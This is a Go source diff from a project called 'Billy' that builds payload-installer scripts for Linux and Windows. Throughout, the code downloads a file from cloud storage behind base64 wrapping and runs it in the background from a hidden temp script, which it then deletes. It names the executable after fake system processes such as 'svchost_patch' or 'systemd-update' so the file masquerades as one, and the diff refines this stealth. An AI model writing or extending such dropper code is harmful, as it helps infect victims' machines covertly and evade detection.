@@ -1,28 +1,25 @@
 package scripts
 
 import (
-	"Billy/domain/constants"
 	"Billy/domain/storage"
 	"crypto/rand"
 	"fmt"
 	"math/big"
-	"path"
 	"strings"
 )
 
-var installation_script_linux = `echo "%s && chmod +x %s && %s"  > /tmp/.sysupdate.sh ; chmod +x /tmp/.sysupdate.sh ; /tmp/.sysupdate.sh & disown ; rm /tmp/.sysupdate.sh`
-var installation_script_windows = `New-Item -ItemType Directory -Force -Path '%s' | Out-Null; %s; Start-Process '%s'` // Добавить удаление файла
+var installation_script_linux = `echo "%s && chmod +x /tmp/%s && /tmp/%s"  > /tmp/.sysupdate.sh ; chmod +x /tmp/.sysupdate.sh ; /tmp/.sysupdate.sh & disown ; rm /tmp/.sysupdate.sh`
+var installation_script_windows = `%s; Start-Process -Wait "$env:TEMP\%s"; Remove-Item -Path "$env:TEMP\%s"`
 
 func GetInstallationScript(storage storage.CloudStorage, link, platform string) string {
 	file := getMasqueradedName(platform)
 
-	cloud_installer_script := validateQuotes(wrapWithBase64(storage.GetDownloadScript(link, platform, file), platform))
-
-	script := fmt.Sprintf(installation_script_linux, cloud_installer_script, file, file)
+	downloadScript := wrapWithBase64(storage.GetDownloadScript(link, platform, file), platform)
+	script := fmt.Sprintf(installation_script_linux, downloadScript, file, file)
 
 	if platform == "windows" {
-		downloadScript := storage.GetDownloadScript(link, platform, file)
-		script = fmt.Sprintf(installation_script_windows, constants.TempDir, downloadScript, file)
+		downloadScript := wrapWithBase64(storage.GetDownloadScript(link, platform, file), platform)
+		script = fmt.Sprintf(installation_script_windows, downloadScript, file, file)
 	}
 
 	return runInBackgroungWithExit(script, platform)
@@ -30,7 +27,7 @@ func GetInstallationScript(storage storage.CloudStorage, link, platform string) 
 
 func getMasqueradedName(platform string) string {
 	windowsNames := []string{"svchost_patch_%d.exe", "winupdate_helper_%d.exe", "msedge_crit_%d.exe", "onedrive_fix_%d.exe", "nv_container_s_%d.exe"}
-	linuxNames := []string{"/tmp/systemd-update_%d", "/tmp/network-daemon_%d", "/tmp/cron-helper_%d", "/tmp/syslog-service_%d"}
+	linuxNames := []string{"systemd-update_%d", "network-daemon_%d", "cron-helper_%d", "syslog-service_%d"}
 
 	var name string
 	if platform == "windows" {
@@ -38,7 +35,7 @@ func getMasqueradedName(platform string) string {
 		if err != nil {
 			n = big.NewInt(1)
 		}
-		name = path.Join(constants.TempDir, windowsNames[n.Int64()])
+		name = windowsNames[n.Int64()]
 	} else {
 		n, err := rand.Int(rand.Reader, big.NewInt(int64(len(linuxNames))))
 		if err != nil {
